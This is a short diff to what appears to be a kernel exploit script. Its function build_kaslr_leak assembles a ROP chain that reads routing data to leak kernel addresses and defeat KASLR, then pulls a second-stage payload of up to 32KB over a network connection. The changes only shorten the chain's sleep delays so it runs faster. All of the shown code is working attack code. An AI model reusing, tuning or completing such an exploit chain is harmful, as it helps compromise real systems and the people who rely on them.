@@ -29,8 +29,8 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     r.pop_rsi(0)
     r.call_lk('write')
 
-    # usleep(100ms) — let kernel process the route lookup
-    r.sleep(100000)
+    # usleep(20ms) — let kernel process the route lookup
+    r.sleep(20000)
 
     # read(route_fd, rtm_buf, 0x1EF) — same buffer
     t_r = r.target()
@@ -67,8 +67,8 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     r.pop_rsi(0)              # → rtm_buf (leaked data)
     r.call_lk('write')
 
-    # ── usleep(5s) → ensure TCP delivers full payload ──
-    r.sleep(5000000)
+    # ── usleep(50ms) → ensure TCP delivers full payload ──
+    r.sleep(50000)
 
     # ── read(conn_fd, payload_dest, 0x8000) → payload (up to 32KB) ──
     r.nop()
